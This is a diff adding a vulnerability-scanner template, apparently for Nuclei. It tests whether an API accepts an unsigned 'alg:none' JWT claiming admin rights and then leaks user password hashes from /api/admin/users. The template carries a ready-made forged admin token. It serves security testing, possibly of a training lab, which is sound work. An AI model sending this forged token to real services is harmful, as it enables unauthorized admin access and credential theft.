@@ -1,0 +1,17 @@
+id: edurange-jwt-algnone-bfla
+info:
+  name: JWT alg:none accepted -> admin BFLA (password hash leak)
+  author: noospire
+  severity: critical
+  tags: jwt,auth-bypass,bfla
+http:
+  - method: GET
+    path: ["{{BaseURL}}/api/admin/users"]
+    headers:
+      Cookie: "session=eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiAxLCAidXNlcm5hbWUiOiAieCIsICJyb2xlIjogImFkbWluIiwgImV4cCI6IDk5OTk5OTk5OTl9."
+    matchers-condition: and
+    matchers:
+      - type: status
+        status: [200]
+      - type: word
+        words: ["password_md5"]
